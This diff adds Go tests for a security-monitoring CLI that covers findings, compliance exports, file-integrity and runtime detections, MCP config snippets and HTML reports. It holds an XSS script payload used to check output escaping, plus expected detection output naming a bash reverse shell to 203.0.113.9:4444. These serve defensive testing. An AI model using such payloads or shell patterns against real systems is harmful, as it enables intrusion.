+	requireValidJSON(t, out)
+	requireContains(t, out, `"boundaries"`)
+	requireContains(t, out, "100.64.0.0/10")
+}
+
+func TestFindingsCommands(t *testing.T) {
+	hub := newTestHub(t)
+	h := newCLI(t)
+	base := []string{"--url", hub.url(), "--key", "test-key"}
+
+	args := append([]string{"findings"}, base...)
+	code, out, _ := h.run(args...)
+	requireCode(t, code, 0)
+	requireContains(t, out, "SSH root login enabled")
+	requireContains(t, out, "CRITICAL")
+	requireContains(t, out, "3 findings")
+
+	args = append([]string{"findings", "--severity", "critical", "--json"}, base...)
+	code, out, _ = h.run(args...)
+	requireCode(t, code, 0)
+	requireValidJSON(t, out)
+	requireContains(t, out, `"count": 1`)
+
+	args = append([]string{"finding", "fp-ssh"}, base...)
+	code, out, _ = h.run(args...)
+	requireCode(t, code, 0)
+	requireContains(t, out, "SSH root login enabled")
+	requireContains(t, out, "AC-17")
+	requireContains(t, out, "Set PermitRootLogin no")
+	requireContains(t, out, "3 days")
+
+	// Interspersed flags: one before and one after the positional fingerprint.
+	args = append([]string{"suppress", "--reason", "accepted risk", "fp-ssh-root-001", "--ttl", "24h"}, base...)
+	code, out, _ = h.run(args...)
+	requireCode(t, code, 0)
+	requireContains(t, out, "Suppressed fp-ssh-root-001 for 24h")
+	requireContains(t, out, "accepted risk")
+	var suppressBody struct {
+		Fingerprint  string `json:"fingerprint"`
+		Reason       string `json:"reason"`
+		ExpiresHours int    `json:"expires_hours"`
+	}
+	if err := json.Unmarshal(hub.lastBodyFor("/api/v1/findings/suppress"), &suppressBody); err != nil {
+		t.Fatalf("decode suppress body: %v", err)
+	}
+	if suppressBody.Fingerprint != "fp-ssh-root-001" || suppressBody.Reason != "accepted risk" || suppressBody.ExpiresHours != 24 {
+		t.Fatalf("suppress body = %+v", suppressBody)
+	}
+
+	args = append([]string{"unsuppress", "fp-ssh-root-001"}, base...)
+	code, out, _ = h.run(args...)
+	requireCode(t, code, 0)
+	requireContains(t, out, "Unsuppressed fp-ssh-root-001")
+	var unsuppressBody struct {
+		Fingerprint string `json:"fingerprint"`
+	}
+	if err := json.Unmarshal(hub.lastBodyFor("/api/v1/findings/unsuppress"), &unsuppressBody); err != nil {
+		t.Fatalf("decode unsuppress body: %v", err)
+	}
+	if unsuppressBody.Fingerprint != "fp-ssh-root-001" {
+		t.Fatalf("unsuppress fingerprint = %q", unsuppressBody.Fingerprint)
+	}
+
+	args = append([]string{"triage", "CVE-2024-6387"}, base...)
+	code, out, _ = h.run(args...)
+	requireCode(t, code, 0)
+	requireContains(t, out, "CVE-2024-6387")
+	requireContains(t, out, "KEV:        YES")
+	requireContains(t, out, "EPSS:")
+	requireContains(t, out, "EXPLOITABLE NOW")
+	requireContains(t, out, "INTERNAL ONLY")
+	requireContains(t, out, "PRESENT MITIGATED")
+	requireContains(t, out, "NOT AFFECTED")
+	requireContains(t, out, "prod-api-1")
+	requireContains(t, out, "db-internal")
+
+	inventory := []struct {
+		kind string
+		want []string
+	}{
+		{"packages", []string{"openssh-server", "9.6p1", "Total: 1 packages"}},
+		{"containers", []string{"nginx-proxy", "nginx:1.27", "Total: 1 containers"}},
+		{"services", []string{"sshd.service", "Total: 1 services"}},
+	}
+	for _, tc := range inventory {
+		args = append([]string{"inventory", tc.kind}, base...)
+		code, out, _ = h.run(args...)
+		requireCode(t, code, 0)
+		for _, want := range tc.want {
+			requireContains(t, out, want)
+		}
+	}
+
+	args = append([]string{"inventory", "packages", "--json"}, base...)
+	code, out, _ = h.run(args...)
+	requireCode(t, code, 0)
+	requireValidJSON(t, out)
+	requireContains(t, out, `"total": 1`)
+}
+
+func TestOpsCommands(t *testing.T) {
+	hub := newTestHub(t)
+	h := newCLI(t)
+	base := []string{"--url", hub.url(), "--key", "test-key"}
+
+	args := append([]string{"compliance"}, base...)
+	code, out, _ := h.run(args...)
+	requireCode(t, code, 0)
+	requireContains(t, out, "Compliance Readiness")
+	requireContains(t, out, "fedramp_moderate")
+	requireContains(t, out, "86%")
+	requireContains(t, out, "NIST 800-53 Rev 5 Control Families")
+	requireContains(t, out, "Access Control")
+	requireContains(t, out, "POAM-2024-001")
+	requireContains(t, out, "Host Compliance Matrix")
+	requireContains(t, out, "OVERDUE")
+
+	args = append([]string{"compliance", "summary", "--json"}, base...)
+	code, out, _ = h.run(args...)
+	requireCode(t, code, 0)
+	requireValidJSON(t, out)
+	requireContains(t, out, `"readiness_score": 86`)
+
+	poamPath := filepath.Join(t.TempDir(), "poam.csv")
+	if err := os.WriteFile(poamPath, []byte("stale\n"), 0o644); err != nil {
+		t.Fatalf("seed poam: %v", err)
+	}
+	args = append([]string{"compliance", "poam", "--out", poamPath}, base...)
+	code, out, _ = h.run(args...)
+	requireCode(t, code, 0)
+	requireContains(t, out, "poam_csv")
+	data, err := os.ReadFile(poamPath)
+	if err != nil {
+		t.Fatalf("read poam: %v", err)
+	}
+	if string(data) != string(hub.poamCSV) {
+		t.Fatalf("poam file = %q, want %q", data, hub.poamCSV)
+	}
+	poamInfo, err := os.Stat(poamPath)
+	if err != nil {
+		t.Fatalf("stat poam: %v", err)
+	}
+	if perm := poamInfo.Mode().Perm(); perm != 0o600 {
+		t.Fatalf("poam permissions = %o, want 600", perm)
+	}
+
+	oscalPath := filepath.Join(t.TempDir(), "oscal.json")
+	args = append([]string{"compliance", "oscal", "--out", oscalPath}, base...)
+	code, out, _ = h.run(args...)
+	requireCode(t, code, 0)
+	requireContains(t, out, "oscal")
+	data, err = os.ReadFile(oscalPath)
+	if err != nil {
+		t.Fatalf("read oscal: %v", err)
+	}
+	requireContains(t, string(data), "assessment-results")
+
+	args = append([]string{"compliance", "poam"}, base...)
+	code, out, _ = h.run(args...)
+	requireCode(t, code, 0)
+	if out != string(hub.poamCSV) {
+		t.Fatalf("stdout poam = %q, want %q", out, hub.poamCSV)
+	}
+
+	args = append([]string{"logs"}, base...)
+	code, out, _ = h.run(args...)
+	requireCode(t, code, 0)
+	requireContains(t, out, "prod-api-1")
+	requireContains(t, out, "Failed password for root")
+	requireContains(t, out, "Archive: driver=parquet")
+	requireContains(t, out, "events=1/42")
+	requireContains(t, out, "partitions=3")
+	requireContains(t, out, "disk=2 KiB")
+
+	args = append([]string{"logs", "--json"}, base...)
+	code, out, _ = h.run(args...)
+	requireCode(t, code, 0)
+	requireValidJSON(t, out)
+	requireContains(t, out, `"total": 42`)
+
+	args = append([]string{"fim"}, base...)
+	code, out, _ = h.run(args...)
+	requireCode(t, code, 0)
+	requireContains(t, out, "FIM: hosts=2")
+	requireContains(t, out, "/etc/ld.so.preload")
+	requireContains(t, out, "alert")
+	requireContains(t, out, "fim_content_changed")
+
+	args = append([]string{"fim", "--json"}, base...)
+	code, out, _ = h.run(args...)
+	requireCode(t, code, 0)
+	requireValidJSON(t, out)
+	requireContains(t, out, `"monitored_files": 4`)
+
+	args = append([]string{"runtime"}, base...)
+	code, out, _ = h.run(args...)
+	requireCode(t, code, 0)
+	requireContains(t, out, "Active Sensors: 1/3")
+	requireContains(t, out, "T1059.004")
+	requireContains(t, out, "Reverse shell")
+	requireContains(t, out, "bash")
+	requireContains(t, out, "203.0.113.9:4444")
+
+	args = append([]string{"runtime", "--json"}, base...)
+	code, out, _ = h.run(args...)
+	requireCode(t, code, 0)
+	requireValidJSON(t, out)
+	requireContains(t, out, `"summary"`)
+	requireContains(t, out, `"events"`)
+
+	args = append([]string{"enroll", "create", "--label", "web-prod", "--ttl", "12h"}, base...)
+	code, out, _ = h.run(args...)
+	requireCode(t, code, 0)
+	requireContains(t, out, "Enrollment token created")
+	requireContains(t, out, "enr_new")
+	requireContains(t, out, "web-prod")
+	requireContains(t, out, "vfe_new")
+	requireContains(t, out, "install.sh")
+	requireContains(t, out, "systemctl status vulnfrog-agent")
+	requireContains(t, out, "AI Agent Enrollment Prompt")
+	var createBody struct {
+		Label    string `json:"label"`
+		TTLHours int    `json:"ttl_hours"`
+	}
+	if err := json.Unmarshal(hub.lastBodyFor("/api/v1/enrollment-tokens"), &createBody); err != nil {
+		t.Fatalf("decode create token body: %v", err)
+	}
+	if createBody.Label != "web-prod" || createBody.TTLHours != 12 {
+		t.Fatalf("create token body = %+v", createBody)
+	}
+
+	args = append([]string{"enroll", "create", "--json"}, base...)
+	code, out, _ = h.run(args...)
+	requireCode(t, code, 0)
+	requireValidJSON(t, out)
+	requireContains(t, out, `"raw_token": "vfe_secret_raw_token"`)
+
+	args = append([]string{"enroll", "list"}, base...)
+	code, out, _ = h.run(args...)
+	requireCode(t, code, 0)
+	requireContains(t, out, "used by db-internal")
+	requireContains(t, out, "expired")
+	requireContains(t, out, "active")
+	requireContains(t, out, "vfe_used")
+
+	args = append([]string{"enroll", "list", "--json"}, base...)
+	code, out, _ = h.run(args...)
+	requireCode(t, code, 0)
+	requireValidJSON(t, out)
+	requireContains(t, out, `"tokens"`)
+
+	args = append([]string{"enroll"}, base...)
+	code, _, _ = h.run(args...)
+	requireCode(t, code, 2)
+
+	args = append([]string{"enroll", "bogus"}, base...)
+	code, _, _ = h.run(args...)
+	requireCode(t, code, 2)
+
+	args = []string{"mcp-config", "--client", "claude", "--url", "https://hub.example", "--key", "secret"}
+	code, out, _ = h.run(args...)
+	requireCode(t, code, 0)
+	requireContains(t, out, `claude mcp add --transport http vulnfrog 'https://hub.example/mcp' --header "Authorization: Bearer $VULNFROG_API_KEY"`)
+	requireContains(t, out, "# Ensure VULNFROG_API_KEY is exported in your environment")
+	requireNotContains(t, out, "Bearer secret")
+
+	args = []string{"mcp-config", "--client", "codex", "--url", "https://hub.example"}
+	code, out, _ = h.run(args...)
+	requireCode(t, code, 0)
+	requireContains(t, out, "[mcp_servers.vulnfrog]")
+	requireContains(t, out, `url = "https://hub.example/mcp"`)
+	requireContains(t, out, `bearer_token_env_var = "VULNFROG_API_KEY"`)
+
+	args = []string{"mcp-config", "--client", "opencode", "--url", "https://hub.example", "--json"}
+	code, out, _ = h.run(args...)
+	requireCode(t, code, 0)
+	requireValidJSON(t, out)
+	requireContains(t, out, `"mcp_url": "https://hub.example/mcp"`)
+	var mcpOut struct {
+		Client  string `json:"client"`
+		MCPURL  string `json:"mcp_url"`
+		Snippet string `json:"snippet"`
+	}
+	if err := json.Unmarshal([]byte(out), &mcpOut); err != nil {
+		t.Fatalf("decode mcp json: %v", err)
+	}
+	if mcpOut.Client != "opencode" || mcpOut.MCPURL != "https://hub.example/mcp" {
+		t.Fatalf("mcp json = %+v", mcpOut)
+	}
+	requireContains(t, mcpOut.Snippet, `"type": "remote"`)
+	requireContains(t, mcpOut.Snippet, `"enabled": true`)
+
+	args = []string{"mcp-config", "--client", "antigravity", "--url", "https://hub.example"}
+	code, out, _ = h.run(args...)
+	requireCode(t, code, 0)
+	requireContains(t, out, `"serverUrl": "https://hub.example/mcp"`)
+	requireContains(t, out, `"mcpServers"`)
+
+	// Unconfigured fallback keeps the template inspectable.
+	args = []string{"mcp-config", "--client", "claude", "--json"}
+	code, out, _ = h.run(args...)
+	requireCode(t, code, 0)
+	requireContains(t, out, `"mcp_url": "https://vulnfrog.example.com/mcp"`)
+	requireContains(t, out, "$VULNFROG_API_KEY")
+
+	args = append([]string{"mcp-config", "--client", "bogus"}, base...)
+	code, _, _ = h.run(args...)
+	requireCode(t, code, 2)
+}
+
+func TestReportHTML(t *testing.T) {
+	hub := newTestHub(t)
+	const payload = `<script>alert("xss")</script>`
+	hub.injectXSS(payload)
+
+	h := newCLI(t)
+	base := []string{"--url", hub.url(), "--key", "test-key"}
+
+	reportPath := filepath.Join(t.TempDir(), "report.html")
+	args := append([]string{"report", "--out", reportPath}, base...)
+	code, out, _ := h.run(args...)
+	requireCode(t, code, 0)
+	requireContains(t, out, "Wrote executive report to")
+
+	raw, err := os.ReadFile(reportPath)
+	if err != nil {
+		t.Fatalf("read report: %v", err)
+	}
+	html := string(raw)
+
+	if !strings.HasPrefix(html, "<!DOCTYPE html>") {
+		t.Fatalf("report does not start with <!DOCTYPE html>")
+	}
+	requireContains(t, html, "<title>Vulnfrog Executive Security &amp; Compliance Report</title>")
+	requireContains(t, html, "Executive Security &amp; Compliance Report")
+	requireContains(t, html, "Fleet Posture &amp; Trust Boundaries")
+	requireContains(t, html, "Public Attack Surface &amp; Attack Paths")
+	requireContains(t, html, "Open Security Findings")
+	requireContains(t, html, "NIST 800-53 Rev 5 Compliance &amp; ConMon SLAs")
+	requireContains(t, html, "Runtime eBPF Detections")
+	requireContains(t, html, "@media print")
+	requireContains(t, html, `:root,:root[data-theme="dark"]{color-scheme:light`)
+	requireContains(t, html, "prefers-color-scheme: dark")
+	requireContains(t, html, "theme-toggle")
+	requireContains(t, html, "oklch(")
+
+	// Fully offline: zero external references anywhere in the document.
+	requireNotContains(t, html, "http://")
+	requireNotContains(t, html, "https://")
+	requireNotContains(t, html, "<link ")
+	requireNotContains(t, html, "<script src")
+	requireNotContains(t, html, "<img ")
+
+	// Adversarial payloads are escaped and never emitted raw.
+	requireContains(t, html, "&lt;script&gt;")
+	if n := strings.Count(html, "&lt;script&gt;"); n < 3 {
+		t.Fatalf("escaped XSS payload appears %d times, want at least 3 (hostname, title, remediation)", n)
+	}
+	requireNotContains(t, html, `<script>alert(`)
+	requireNotContains(t, html, `alert("xss")`)
+
+	// stdout mode emits the same self-contained document.
+	args = append([]string{"report"}, base...)
+	code, out, _ = h.run(args...)
+	requireCode(t, code, 0)
+	if !strings.HasPrefix(out, "<!DOCTYPE html>") {
+		t.Fatalf("stdout report does not start with <!DOCTYPE html>")
+	}
+
+	// JSON bundle mode exposes every section.
+	jsonPath := filepath.Join(t.TempDir(), "report.json")
+	args = append([]string{"report", "--json", "--out", jsonPath}, base...)
+	code, out, _ = h.run(args...)
+	requireCode(t, code, 0)
+	requireContains(t, out, "Wrote report bundle")
+	bundleRaw, err := os.ReadFile(jsonPath)
+	if err != nil {
+		t.Fatalf("read report bundle: %v", err)
+	}
+	if !json.Valid(bundleRaw) {
+		t.Fatalf("report bundle is not valid JSON: %s", bundleRaw)
+	}
+	var bundle map[string]json.RawMessage
+	if err := json.Unmarshal(bundleRaw, &bundle); err != nil {
+		t.Fatalf("decode report bundle: %v", err)
+	}
+	for _, key := range []string{"generated_at", "health", "overview", "hosts", "attack_surface", "findings", "compliance", "runtime"} {
+		if _, ok := bundle[key]; !ok {
+			t.Fatalf("report bundle missing key %q", key)
+		}
+	}
+
+	// Compliance and runtime are best-effort: report must still render.
+	partial := newTestHub(t)
+	partial.failPaths = map[string]bool{
+		"/api/v1/compliance/summary": true,
+		"/api/v1/runtime/summary":    true,
+	}
+	h2 := newCLI(t)
+	args = []string{"report", "--url", partial.url(), "--key", "test-key"}
+	code, out, _ = h2.run(args...)
+	requireCode(t, code, 0)
+	requireContains(t, out, "Compliance summary was unavailable")
+	requireContains(t, out, "Runtime summary was unavailable")
+}
+
+func TestSaveConfigFileTightensPermissions(t *testing.T) {
+	dir := filepath.Join(t.TempDir(), "nested", "vulnfrog")
+	if err := os.MkdirAll(dir, 0o755); err != nil {
+		t.Fatalf("mkdir: %v", err)
+	}
+	path := filepath.Join(dir, "config.yaml")
+	if err := os.WriteFile(path, []byte("hub_url: https://old.example\n"), 0o644); err != nil {
+		t.Fatalf("seed config: %v", err)
+	}
+	if err := saveConfigFile(path, CLIConfig{HubURL: "https://hub.example", APIKey: "key"}); err != nil {
+		t.Fatalf("save config: %v", err)
+	}
+	fileInfo, err := os.Stat(path)
+	if err != nil {
+		t.Fatalf("stat config: %v", err)
+	}
+	if perm := fileInfo.Mode().Perm(); perm != 0o600 {
+		t.Fatalf("config permissions = %o, want 600", perm)
+	}
+	dirInfo, err := os.Stat(dir)
+	if err != nil {
+		t.Fatalf("stat dir: %v", err)
+	}
+	if perm := dirInfo.Mode().Perm(); perm != 0o700 {
+		t.Fatalf("config directory permissions = %o, want 700", perm)
+	}
+}
+
+func TestClassifyIPZones(t *testing.T) {
+	cases := []struct {
+		raw  string
+		zone string
+		cidr string
+	}{
+		{"100.64.0.5", "mesh", "100.64.0.0/10"},
+		{"172.17.0.1", "docker", ""},
+		{"172.20.1.5", "lan", "172.20.1.0/24"},
+		{"fd12:3456:789a:1::5", "lan", "fd12:3456:789a:1::/64"},
+		{"", "unknown", ""},
+		{"not-an-ip", "unknown", ""},
+		{"0.0.0.0", "unknown", ""},
+		{"::ffff:10.0.1.5", "lan", "10.0.1.0/24"},
+	}
+	for _, tc := range cases {
+		got := classifyIP(tc.raw)
+		if string(got.Zone) != tc.zone {
+			t.Errorf("classifyIP(%q).Zone = %q, want %q", tc.raw, got.Zone, tc.zone)
+		}
+		if tc.cidr != "" && got.CIDR != tc.cidr {
+			t.Errorf("classifyIP(%q).CIDR = %q, want %q", tc.raw, got.CIDR, tc.cidr)
+		}
+	}
+}
+
+func TestResolveHostIDDuplicateHostname(t *testing.T) {
+	hub := newTestHub(t)
+	dup := hub.hosts[0]
+	dup.Hostname = "dup-host"
+	dup.ID = "hst_dup1"
+	other := dup
+	other.ID = "hst_dup2"
+	hub.hosts = append(hub.hosts, dup, other)
+
+	c := newHubClient(hub.url(), "test-key", nil)
+	_, err := c.ResolveHostID(context.Background(), "dup-host")
+	if err == nil {
+		t.Fatal("ResolveHostID accepted a duplicated exact hostname")
+	}
+	if !strings.Contains(strings.ToLower(err.Error()), "ambiguous") {
+		t.Fatalf("ResolveHostID error = %v, want ambiguity", err)
+	}
+}
+
+func TestMCPConfigSnippetsEscapeSpecialChars(t *testing.T) {
+	h := newCLI(t)
+	key := "vfk_a\"b$c\\d`e f"
+	url := "https://hub.example/base?x=1&y=\"z\"&p=a$b\\c`d e"
+	mcpURL := strings.TrimRight(url, "/") + "/mcp"
+
+	code, out, _ := h.run("mcp-config", "--client", "claude", "--url", url, "--key", key)
+	requireCode(t, code, 0)
+	requireContains(t, out, "$VULNFROG_API_KEY")
+	requireNotContains(t, out, key)
+	requireNotContains(t, out, "Bearer vfk_")
+	requireContains(t, out, "Authorization: Bearer $VULNFROG_API_KEY")
+
+	for _, client := range []string{"opencode", "antigravity"} {
+		code, out, _ = h.run("mcp-config", "--client", client, "--url", url, "--key", key, "--json")
+		requireCode(t, code, 0)
+		requireValidJSON(t, out)
+		var mcpOut struct {
+			Snippet string `json:"snippet"`
+		}
+		if err := json.Unmarshal([]byte(out), &mcpOut); err != nil {
+			t.Fatalf("decode %s mcp json: %v", client, err)
+		}
+		var snippet map[string]any
+		if err := json.Unmarshal([]byte(mcpOut.Snippet), &snippet); err != nil {
+			t.Fatalf("%s snippet is not valid JSON: %v\n%s", client, err, mcpOut.Snippet)
+		}
+		var headers map[string]any
+		if client == "opencode" {
+			mcp, _ := snippet["mcp"].(map[string]any)
+			server, _ := mcp["vulnfrog"].(map[string]any)
+			if server["url"] != mcpURL {
+				t.Fatalf("%s snippet url = %v, want %q", client, server["url"], mcpURL)
+			}
+			headers, _ = server["headers"].(map[string]any)
+		} else {
+			servers, _ := snippet["mcpServers"].(map[string]any)
+			server, _ := servers["vulnfrog"].(map[string]any)
+			if server["serverUrl"] != mcpURL {
+				t.Fatalf("%s snippet serverUrl = %v, want %q", client, server["serverUrl"], mcpURL)
+			}
+			headers, _ = server["headers"].(map[string]any)
+		}
+		if got, _ := headers["Authorization"].(string); got != "Bearer "+key {
+			t.Fatalf("%s Authorization = %q, want the configured key embedded", client, got)
+		}
+	}
+}
+
+func TestMCPConfigWarnsOnBrokenConfig(t *testing.T) {
+	h := newCLI(t)
+	if err := os.WriteFile(h.configPath, []byte("hub_url: [broken\n"), 0o600); err != nil {
+		t.Fatalf("write broken config: %v", err)
+	}
+	code, out, errOut := h.run("mcp-config", "--client", "claude")
+	requireCode(t, code, 0)
+	requireContains(t, errOut, "warning")
+	requireContains(t, out, "https://vulnfrog.example.com/mcp")
+}
+
+func TestComplianceZeroSLADueAt(t *testing.T) {
+	hub := newTestHub(t)
+	hub.compliance.SLAItems[0].SLADueAt = time.Time{}
+	h := newCLI(t)
+	code, out, _ := h.run("compliance", "--url", hub.url(), "--key", "test-key")
+	requireCode(t, code, 0)
+	requireContains(t, out, "POAM-2024-001")
+	requireNotContains(t, out, "OVERDUE")
+}
+
+func TestEnrollListUsedWithoutHost(t *testing.T) {
+	hub := newTestHub(t)
+	hub.tokens = []models.EnrollmentToken{{
+		ID: "enr_orphan", WorkspaceID: models.DefaultWorkspaceID, Label: "orphan",
+		TokenPrefix: "vfe_orphan", ExpiresAt: time.Now().UTC().Add(time.Hour),
+		UsedAt: ptrTime(time.Now().UTC().Add(-time.Minute)),
+	}}
+	h := newCLI(t)
+	code, out, _ := h.run("enroll", "list", "--url", hub.url(), "--key", "test-key")
+	requireCode(t, code, 0)
+	requireContains(t, out, "used")
+	requireNotContains(t, out, "active")
+}
+
+func TestFIMHidesVerifiedAndShowsMissing(t *testing.T) {
+	hub := newTestHub(t)
+	hub.fim.Entries = append(hub.fim.Entries, models.FIMFileStatus{
+		HostID: "hst_api1", Hostname: "prod-api-1", Path: "/etc/missing.conf", Exists: false,
+	})
+	hub.fim.Summary.MonitoredFiles = len(hub.fim.Entries)
+
+	h := newCLI(t)
+	base := []string{"--url", hub.url(), "--key", "test-key"}
+	code, out, _ := h.run(append([]string{"fim"}, base...)...)
+	requireCode(t, code, 0)
+	requireContains(t, out, "/etc/ld.so.preload")
+	requireContains(t, out, "/etc/missing.conf")
+	requireContains(t, out, "missing")
+	requireNotContains(t, out, "/etc/shadow")
+
+	empty := newTestHub(t)
+	empty.fim.Entries = nil
+	empty.fim.Summary.MonitoredFiles = 4
+	h2 := newCLI(t)
+	code, out, _ = h2.run("fim", "--url", empty.url(), "--key", "test-key")
+	requireCode(t, code, 0)
+	requireContains(t, out, "No per-file FIM entries returned")
+	requireNotContains(t, out, "All monitored files verified")
+}
+
+func TestReportEmptyFleet(t *testing.T) {
+	hub := newTestHub(t)
+	hub.hosts = nil
+	hub.overview = models.FleetOverview{}
+	hub.surface = nil
+	hub.findings = nil
+	hub.compliance = models.ComplianceSummary{}
+	hub.runtime = models.RuntimeSummaryResponse{}
+	h := newCLI(t)
+	base := []string{"--url", hub.url(), "--key", "test-key"}
+
+	code, out, errOut := h.run(append([]string{"report"}, base...)...)
+	requireCode(t, code, 0)
+	if strings.TrimSpace(errOut) != "" {
+		t.Fatalf("unexpected stderr: %s", errOut)
+	}
+	if !strings.HasPrefix(out, "<!DOCTYPE html>") {
+		t.Fatalf("empty-fleet report does not start with <!DOCTYPE html>")
+	}
+	requireContains(t, out, "No hosts enrolled.")
+	requireContains(t, out, "No open findings.")
+
+	path := filepath.Join(t.TempDir(), "report.html")
+	code, _, _ = h.run(append([]string{"report", "--out", path}, base...)...)
+	requireCode(t, code, 0)
+	info, err := os.Stat(path)
+	if err != nil {
+		t.Fatalf("stat report: %v", err)
+	}
+	if perm := info.Mode().Perm(); perm != 0o600 {
+		t.Fatalf("report permissions = %o, want 600", perm)
+	}
+}
+
+func TestReportTemplateCaseInsensitiveFamilyStatus(t *testing.T) {
+	tmpl, err := reportParseTemplate()
+	if err != nil {
+		t.Fatalf("parse report template: %v", err)
+	}
+	data := reportHTMLData{
+		HasCompliance: true,
+		Families: []models.ComplianceControlFamilySummary{
+			{Family: "AC", Name: "Access Control", Status: "PASS"},
+			{Family: "SC", Name: "System and Communications Protection", Status: "Warn"},
+		},
+		FindingsNote: "0 open",
+	}
+	var buf bytes.Buffer
+	if err := tmpl.Execute(&buf, data); err != nil {
+		t.Fatalf("render report: %v", err)
+	}
+	html := buf.String()
+	requireContains(t, html, `class="badge ok">PASS`)
+	requireContains(t, html, `class="badge warn">Warn`)
+}
+
+func TestReportFindingsCapAnnotation(t *testing.T) {
+	findings := make([]models.Finding, reportFindingLimit)
+	for i := range findings {
+		findings[i] = models.Finding{Severity: models.SeverityLow, Title: "finding"}
+	}
+	data := reportBuildData(
+		HealthResponse{},
+		models.FleetOverview{FindingCounts: models.SeverityCounts{Critical: 1, High: 99, Medium: 300, Low: 200}},
+		nil, nil, findings, nil, nil, time.Now().UTC(),
+	)
+	requireContains(t, data.FindingsNote, "showing 500 of 600 open")
+}
+
+func TestUsageValidation(t *testing.T) {
+	h := newCLI(t)
+
+	for _, tc := range []struct {
+		name string
+		args []string
+	}{
+		{"compliance bogus", []string{"compliance", "bogus"}},
+		{"enroll bogus", []string{"enroll", "bogus"}},
+		{"enroll empty ttl", []string{"enroll", "create", "--ttl", ""}},
+		{"suppress positional and flag", []string{"suppress", "fp-1", "--fingerprint", "fp-1", "--reason", "x"}},
+		{"unsuppress empty", []string{"unsuppress", ""}},
+		{"triage port range", []string{"triage", "--port", "-5"}},
+		{"findings limit zero", []string{"findings", "--limit", "0"}},
+	} {
+		code, _, _ := h.run(tc.args...)
+		if code != 2 {
+			t.Errorf("%s exit code = %d, want 2", tc.name, code)
+		}
+	}
+}
